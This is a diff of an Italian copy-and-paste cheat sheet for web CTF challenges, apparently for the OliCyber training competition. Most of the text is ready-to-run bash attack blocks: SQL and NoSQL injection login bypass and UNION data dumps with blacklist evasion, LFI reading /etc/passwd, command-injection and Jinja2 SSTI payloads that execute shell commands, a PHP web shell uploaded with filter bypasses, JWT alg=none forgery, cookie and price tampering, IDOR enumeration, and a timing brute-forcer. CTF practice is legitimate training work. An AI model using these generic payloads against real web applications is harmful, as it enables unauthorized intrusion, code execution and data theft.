@@ -1,33 +1,32 @@
 # Ricettario Web — copia & incolla (CySec P1)
 
 **Come si usa.** Tu sei il solver: imposti l'URL una volta, poi per ogni tipologia **incolli il
-blocco** nel terminale. Se compare `flag{...}` hai finito; altrimenti passa alla tipologia dopo.
-I blocchi sono generici: dove serve, in cima c'è una variabile `# <-- adatta` (endpoint o nome di
-un parametro) da cambiare in base a quello che vedi.
+blocco** nel terminale. Se compare `flag{...}` hai finito; altrimenti passi alla tipologia dopo.
+I blocchi contengono **solo comandi** (paste pulito e veloce): spiegazioni e cosa adattare stanno
+nel testo *sopra* ogni blocco. Ogni blocco finisce con `grep -aoE 'flag\{[^}]*\}'` (se non stampa
+nulla, non è quella tipologia). Flag di `curl`: `-s` silenzia, `-k` ignora TLS, `-i` include gli
+header.
+
+**Imposta l'URL** (metti lo slug della challenge, senza `/` finale):
 
 ```bash
-U=http://SLUG.challs.olicyber.it      # <-- metti lo slug della challenge (senza / finale)
+U=http://SLUG.challs.olicyber.it
 ```
-
-Ogni blocco termina con `grep -aoE 'flag\{[^}]*\}'`: se non stampa nulla, quella tipologia non è
-(o va adattata). `-s` silenzia, `-k` ignora TLS, `-i` include gli header.
 
 ---
 
-## 0. Triage — da dove parto (incolla sempre questo per primo)
+## 0. Triage — incolla sempre questo per primo
+
+Scarica home+header, sorgenti/backup e file nascosti, salva in `/tmp/triage.txt` e cerca subito la
+flag; poi elenca metodi HTTP, cookie, form, parametri e commenti trovati.
 
 ```bash
-# 1) header + corpo della home   2) sorgente/backup   3) file nascosti  -> cerca subito la flag
-{ curl -sik "$U/";
-  for p in '?source' '?s' '?source=1' 'index.phps' 'index.php.bak' 'index.php~' \
-           'robots.txt' 'sitemap.xml' '.git/HEAD' 'flag' 'flag.txt' 'backup.zip'; do
-    echo "== /$p =="; curl -sk "$U/$p"; echo; done; } | tee /tmp/triage.txt | grep -aoE 'flag\{[^}]*\}'
-# metodi HTTP ammessi (a volte la flag è dietro un metodo strano)
+{ curl -sik "$U/"; for p in '?source' '?s' '?source=1' 'index.phps' 'index.php.bak' 'index.php~' 'robots.txt' 'sitemap.xml' '.git/HEAD' 'flag' 'flag.txt' 'backup.zip'; do echo "== /$p =="; curl -sk "$U/$p"; echo; done; } | tee /tmp/triage.txt | grep -aoE 'flag\{[^}]*\}'
 curl -sik -X OPTIONS "$U/" | grep -i '^allow'
-# guarda cosa c'è: form, parametri, cookie, commenti
 grep -aoiE "set-cookie:[^;]*|<form[^>]*>|name=\"[a-z_]+\"|action=\"[^\"]*\"|<!--.*-->" /tmp/triage.txt | sort -u
 ```
-Letto questo, scegli la tipologia:
+
+In base a cosa hai visto, vai alla tipologia:
 
 | Visto nel triage | Vai a |
 |---|---|
@@ -49,155 +48,175 @@ Letto questo, scegli la tipologia:
 
 ## 1. Info nascosta (header / sorgente / robots / metodi)
 
-**Quando:** flag o indizi fuori dalla pagina visibile.
+**Quando:** flag o indizi fuori dalla pagina visibile (header, metodi, sorgente, robots).
+
 ```bash
-curl -sik "$U/" | grep -aoE 'flag\{[^}]*\}'                 # negli header
+curl -sik "$U/" | grep -aoE 'flag\{[^}]*\}'
 for m in FLAG DEBUG PUT OPTIONS TRACE; do curl -sik -X $m "$U/"; done | grep -aoE 'flag\{[^}]*\}'
-curl -sik "$U/robots.txt"; curl -sk "$U/?source"; curl -sk "$U/?s"   # path/sorgente nascosti
+curl -sik "$U/robots.txt"; curl -sk "$U/?source"; curl -sk "$U/?s"
 ```
 
 ## 2. Cookie / sessione
 
-**Quando:** c'è un `Set-Cookie` con ruolo, un numero o del base64.
+**Quando:** c'è un `Set-Cookie` con un ruolo, un numero o del base64. Il primo comando mostra il
+cookie; il secondo prova valori comuni su nomi comuni.
+
 ```bash
-curl -sik "$U/" | grep -i set-cookie                        # che cookie c'è
-# prova valori comuni su nomi comuni di cookie
-for n in role admin is_admin user cookies session account premium level auth; do
-  for v in admin true 1 0 999999 99999999; do
-    curl -sk -H "Cookie: $n=$v" "$U/"; done; done | grep -aoE 'flag\{[^}]*\}'
+curl -sik "$U/" | grep -i set-cookie
+for n in role admin is_admin user cookies session account premium level auth; do for v in admin true 1 0 999999 99999999; do curl -sk -H "Cookie: $n=$v" "$U/"; done; done | grep -aoE 'flag\{[^}]*\}'
 ```
-Se il cookie è **base64 di un JSON** (es. `eyJ...` che decodifica in `{"user":"..","admin":false}`):
+
+**Cookie = base64 di un JSON** (es. `eyJ...` → `{"user":"..","admin":false}`). **Adatta:** `C` =
+valore attuale del cookie; nel 4° comando il nome del cookie (`session`) e il campo da manomettere.
+
 ```bash
-C='IL_COOKIE'                                               # <-- il valore attuale
-echo "$C" | base64 -d; echo                                 # guarda il JSON
-NEW=$(echo -n '{"admin":true}' | base64 -w0)                # manometti e ricodifica
-curl -sk -H "Cookie: session=$NEW" "$U/" | grep -aoE 'flag\{[^}]*\}'   # <-- adatta nome cookie/campo
+C='IL_COOKIE'
+echo "$C" | base64 -d; echo
+NEW=$(echo -n '{"admin":true}' | base64 -w0)
+curl -sk -H "Cookie: session=$NEW" "$U/" | grep -aoE 'flag\{[^}]*\}'
 ```
 
 ## 3. Login bypass (SQLi / type juggle / NoSQL / magic hash)
 
-**Quando:** c'è un form di login.
+**Quando:** c'è un form di login. **Adatta:** `L` = endpoint del login (spesso `/` o `/login.php`,
+lo vedi dall'`action` nel triage).
+
 ```bash
-L="$U/"                                                     # <-- endpoint del login (es. / , /login.php)
-# SQLi: salta il controllo password
-for p in "admin'-- -" "admin'#" "' OR '1'='1'-- -" "' OR 1=1-- -" "admin') -- -"; do
-  curl -sk --data-urlencode "username=$p" --data "password=x" "$L"; done | grep -aoE 'flag\{[^}]*\}'
-# type juggle PHP (campo come array)
+L="$U/"
+for p in "admin'-- -" "admin'#" "' OR '1'='1'-- -" "' OR 1=1-- -" "admin') -- -"; do curl -sk --data-urlencode "username=$p" --data "password=x" "$L"; done | grep -aoE 'flag\{[^}]*\}'
 curl -sk --data 'username=admin&password[]=' "$L" | grep -aoE 'flag\{[^}]*\}'
-# NoSQL (Mongo)
-curl -sk -H 'Content-Type: application/json' \
-  --data '{"username":{"$ne":null},"password":{"$ne":null}}' "$L" | grep -aoE 'flag\{[^}]*\}'
-```
-**Magic hash** (il sorgente mostra `md5($x)==` loose): usa un input il cui md5 inizia per `0e`:
-```bash
-curl -sk --data-urlencode "password=240610708" "$L" | grep -aoE 'flag\{[^}]*\}'   # md5 = 0e462...
+curl -sk -H 'Content-Type: application/json' --data '{"username":{"$ne":null},"password":{"$ne":null}}' "$L" | grep -aoE 'flag\{[^}]*\}'
 ```
 
-## 4. SQLi: estrarre dati (UNION) + bypass blacklist
+**Magic hash:** se il sorgente mostra `md5($x)==` (confronto loose), un input il cui md5 inizia per
+`0e` passa. `240610708` ha md5 `0e462...`.
 
-**Quando:** un parametro entra in una query e puoi leggere l'output.
 ```bash
-P=id                                                        # <-- parametro iniettabile
-# trova il numero di colonne (ferma quando dà errore)
+curl -sk --data-urlencode "password=240610708" "$L" | grep -aoE 'flag\{[^}]*\}'
+```
+
+## 4. SQLi: estrarre dati (UNION)
+
+**Quando:** un parametro entra in una query e leggi l'output. **Adatta:** `P` = parametro
+iniettabile; nei comandi UNION il numero di colonne (es. 3) e `TAB`/`COL` trovati ai passi prima.
+Il 1° comando trova quante colonne ci sono.
+
+```bash
+P=id
 for n in 1 2 3 4 5; do curl -sk "$U/?$P=1 ORDER BY $n-- -" | grep -qi error && { echo "col < $n"; break; }; done
-# dump schema e dati (adatta il numero di colonne, es. 3, e TAB/COL trovati)
 curl -sk "$U/?$P=0 UNION SELECT 1,group_concat(table_name),3 FROM information_schema.tables-- -"
 curl -sk "$U/?$P=0 UNION SELECT 1,group_concat(column_name),3 FROM information_schema.columns WHERE table_name='TAB'-- -"
 curl -sk "$U/?$P=0 UNION SELECT 1,COL,3 FROM TAB-- -" | grep -aoE 'flag\{[^}]*\}'
 ```
+
 **Blacklist** che toglie `UNION/SELECT/FROM` una volta sola → **annida** le parole:
 `UNUNIONION`, `SELSELECTECT`, `FRFROMOM` (anche dentro i nomi di tabella/colonna).
 
 ## 5. Tampering (prezzo / ruolo / campi hidden)
 
-**Quando:** un form ha campi `hidden` (prezzo, id, ruolo) o un "compra".
+**Quando:** un form ha campi `hidden` (prezzo, id, ruolo) o un pulsante "compra". **Adatta:** `A` =
+`action` del form; `id=2` → l'id dell'oggetto che dà la flag.
+
 ```bash
-A="$U/buy.php"                                              # <-- action del form (dal triage)
-for f in 'costo=0' 'price=0' 'prezzo=0' 'amount=0' 'admin=1' 'role=admin' 'saldo=999999' 'is_admin=true'; do
-  curl -sk --data "id=2&$f" "$A"; done | grep -aoE 'flag\{[^}]*\}'   # <-- adatta id/nome campo
+A="$U/buy.php"
+for f in 'costo=0' 'price=0' 'prezzo=0' 'amount=0' 'admin=1' 'role=admin' 'saldo=999999' 'is_admin=true'; do curl -sk --data "id=2&$f" "$A"; done | grep -aoE 'flag\{[^}]*\}'
 ```
 
 ## 6. LFI / lettura file
 
-**Quando:** un parametro contiene un nome di file / pagina.
+**Quando:** un parametro contiene un nome di file/pagina. **Adatta:** `P` = nome del parametro
+(`page`, `file`, `f`, `lang`...). L'output di `php://filter` è base64: decodificalo con
+`echo 'LA_STRINGA' | base64 -d` per leggere dov'è la flag.
+
 ```bash
-P=page                                                      # <-- parametro file (page, file, f, lang...)
-for v in 'php://filter/convert.base64-encode/resource=index.php' \
-         '../../../../etc/passwd' '/flag' '/flag.txt' '....//....//....//etc/passwd'; do
-  echo "== $v =="; curl -sk "$U/?$P=$v"; echo; done | grep -aiE 'flag\{|root:.*:0:0'
-# l'output di php://filter è base64:  echo 'LA_STRINGA' | base64 -d   (leggi dove sta la flag)
+P=page
+for v in 'php://filter/convert.base64-encode/resource=index.php' '../../../../etc/passwd' '/flag' '/flag.txt' '....//....//....//etc/passwd'; do echo "== $v =="; curl -sk "$U/?$P=$v"; echo; done | grep -aiE 'flag\{|root:.*:0:0'
 ```
 
 ## 7. Command injection
 
-**Quando:** un parametro finisce in un comando di sistema (ping, dns, convert...).
+**Quando:** un parametro finisce in un comando di sistema (ping, dns, convert...). **Adatta:** `P`
+= parametro vulnerabile. Se ci sono **filtri**: spazio → `${IFS}` o `%09` (TAB); parola vietata
+(`flag`) → `fl'a'g`; trova il file → `find${IFS}/${IFS}-iname${IFS}'fl*g*'`.
+
 ```bash
-P=host                                                      # <-- parametro vulnerabile
-for s in ';cat /flag*' '|cat /flag*' '$(cat /flag*)' '`cat /flag*`' $'\ncat /flag*'; do
-  curl -sk --data-urlencode "$P=127.0.0.1$s" "$U/"; done | grep -aoE 'flag\{[^}]*\}'
+P=host
+for s in ';cat /flag*' '|cat /flag*' '$(cat /flag*)' '`cat /flag*`' $'\ncat /flag*'; do curl -sk --data-urlencode "$P=127.0.0.1$s" "$U/"; done | grep -aoE 'flag\{[^}]*\}'
 ```
-Se ci sono **filtri**: spazio → `${IFS}` o `%09` (TAB); parola vietata (`flag`) → `fl'a'g`;
-trova il file → `find${IFS}/${IFS}-iname${IFS}'fl*g*'`.
 
 ## 8. SSTI (template injection)
 
-**Quando:** quello che scrivi viene "calcolato" (es. `{{7*7}}` → `49`).
+**Quando:** quello che scrivi viene "calcolato" (es. `{{7*7}}` → `49`). **Adatta:** `P` = parametro
+riflesso. Se il 1° comando stampa `SSTI Jinja2`, usa il 2°; altri motori: `${7*7}`, `<%= 7*7 %>`,
+`#{7*7}`.
+
 ```bash
-P=name                                                      # <-- parametro riflesso
+P=name
 curl -sk --data-urlencode "$P={{7*7}}" "$U/" | grep -q 49 && echo "SSTI Jinja2"
-curl -sk --data-urlencode "$P={{cycler.__init__.__globals__.os.popen('cat /flag*').read()}}" "$U/" \
-  | grep -aoE 'flag\{[^}]*\}'
-# altri motori:  {{7*7}}  ${7*7}  <%= 7*7 %>  #{7*7}
+curl -sk --data-urlencode "$P={{cycler.__init__.__globals__.os.popen('cat /flag*').read()}}" "$U/" | grep -aoE 'flag\{[^}]*\}'
 ```
 
 ## 9. Upload → web shell (RCE)
 
-**Quando:** puoi caricare un file.
+**Quando:** puoi caricare un file. **Adatta:** `F` = `action` del form di upload. Il blocco carica
+una shell PHP (anche con magic bytes + doppia estensione se filtra) e stampa il path dove è finita.
+
 ```bash
-F="$U/"                                                     # <-- action del form di upload
+F="$U/"
 echo '<?php system($_GET["c"]);?>' > /tmp/s.php
-printf 'GIF89a;\n<?php system($_GET["c"]);?>' > /tmp/s.gif.php   # se filtra: magic bytes + doppia estensione
-for up in '/tmp/s.php;type=image/png' '/tmp/s.gif.php;type=image/gif'; do
-  curl -sik -F "file=@$up" "$F" | grep -aioE '/[a-z0-9_./-]*uploads?/[a-z0-9_./-]+\.ph[a-z0-9]*'; done
-# apri il path che torna qui sopra ed esegui:
-# curl -sk "$U/uploads/<path>/s.php?c=cat+/flag*" | grep -aoE 'flag\{[^}]*\}'
+printf 'GIF89a;\n<?php system($_GET["c"]);?>' > /tmp/s.gif.php
+for up in '/tmp/s.php;type=image/png' '/tmp/s.gif.php;type=image/gif'; do curl -sik -F "file=@$up" "$F" | grep -aioE '/[a-z0-9_./-]*uploads?/[a-z0-9_./-]+\.ph[a-z0-9]*'; done
+```
+
+Poi **sostituisci `<path>`** con quello stampato sopra ed esegui:
+
+```bash
+curl -sk "$U/uploads/<path>/s.php?c=cat+/flag*" | grep -aoE 'flag\{[^}]*\}'
 ```
 
 ## 10. IDOR / token prevedibile (API)
 
-**Quando:** URL tipo `/api/.../<id>` o un `?token=`.
+**Quando:** URL tipo `/api/.../<id>` o un `?token=`. Il 1° blocco scorre gli id; il 2° rigenera un
+token base64 per `admin`. **Adatta:** i path `api/note`/`api/user` e l'endpoint del token.
+
 ```bash
 for i in $(seq 0 30); do curl -sk "$U/api/note/$i"; curl -sk "$U/api/user/$i"; done | grep -aoE 'flag\{[^}]*\}'
-# token = base64 di un dato noto? rigenera per 'admin' e vai diretto:
-T=$(echo -n admin | base64); curl -sk "$U/change-password.php?token=$T" | grep -aoE 'flag\{[^}]*\}'  # <-- adatta
+```
+
+```bash
+T=$(echo -n admin | base64); curl -sk "$U/change-password.php?token=$T" | grep -aoE 'flag\{[^}]*\}'
 ```
 
 ## 11. .git esposto
 
-**Quando:** `curl "$U/.git/HEAD"` risponde `ref: ...`.
+**Quando:** `curl "$U/.git/HEAD"` risponde `ref: ...`. Il 1° comando clona e cerca la flag; se il
+clone non va (niente listing), il 2° mostra gli hash dei commit da leggere a mano.
+
 ```bash
 rm -rf /tmp/g && git clone "$U/.git" /tmp/g 2>/dev/null && grep -raoE 'flag\{[^}]*\}' /tmp/g
-# se il clone non va (no listing): prendi gli hash dei commit e leggili
 curl -sk "$U/.git/logs/HEAD"
 ```
 
 ## 12. JWT / cookie firmato
 
-**Quando:** token `eyJ...` (JWT) o cookie con `--<hmac>` (Rack) / `.` (Flask).
+**Quando:** token `eyJ...` (JWT) o cookie con `--<hmac>` (Rack) / `.` (Flask). Il blocco forgia un
+JWT `alg=none` (firma vuota) con `admin=true`. Se il server vuole una firma vera ma il secret è
+debole: `jwt_tool -C -d /usr/share/dict/words <token>` (JWT) oppure
+`flask-unsign --unsign --wordlist ...` e poi `--sign --cookie "{'admin':True}" --secret <trovato>`.
+
 ```bash
-# JWT alg=none (firma vuota), payload con admin=true
 H=$(echo -n '{"alg":"none","typ":"JWT"}' | base64 -w0 | tr '+/' '-_' | tr -d '=')
 B=$(echo -n '{"admin":true,"user":"admin"}' | base64 -w0 | tr '+/' '-_' | tr -d '=')
 curl -sk -H "Authorization: Bearer $H.$B." "$U/" | grep -aoE 'flag\{[^}]*\}'
-# secret debole:  jwt_tool -C -d /usr/share/dict/words <token>  (poi rifirma con admin=true)
-# Flask:  flask-unsign --unsign --wordlist ... ; poi --sign --cookie "{'admin':True}" --secret <trovato>
 ```
 
 ## 13. Timing (confronto char-by-char)
 
-**Quando:** la risposta è più lenta quando indovini un carattere.
+**Quando:** la risposta è più lenta quando indovini un carattere. **Adatta:** `P` = parametro,
+`K` = prefisso noto. Scopre un carattere alla volta (il più lento) finché trova `}`.
+
 ```bash
-P=flag; K='flag{'                                           # <-- parametro e prefisso noto
+P=flag; K='flag{'
 for pos in $(seq 1 40); do best=''; bt=0
   for c in {a..z} {0..9} _ '}'; do
     t=$( { /usr/bin/time -p curl -so /dev/null --data-urlencode "$P=$K$c" "$U/"; } 2>&1 | awk '/real/{print $2}')
@@ -211,8 +230,8 @@ for pos in $(seq 1 40); do best=''; bt=0
 
 - **Crypto lato client** (chiave/AES nel JS): apri la console (F12) e chiama la funzione della
   pagina, oppure `echo 'U2FsdGVk...' | openssl enc -aes-256-cbc -d -a -pass pass:CHIAVE -md md5`.
-- **SSRF + proof-of-work**: risolvi la PoW (sha256 con N zeri), poi fai fetchare al server un
-  URL interno (`http://127.0.0.1/…`, `file:///flag`).
+- **SSRF + proof-of-work**: risolvi la PoW (sha256 con N zeri), poi fai fetchare al server un URL
+  interno (`http://127.0.0.1/…`, `file:///flag`).
 - **Random/firma prevedibile**: se il seme è il tempo (`srand(time())`, `mt_rand`), riproduci la
   sequenza con lo stesso seme e rigenera il token.
 - **Stego** (flag in un'immagine): `strings img`, `exiftool img`, `binwalk -e img`, `zsteg img.png`.
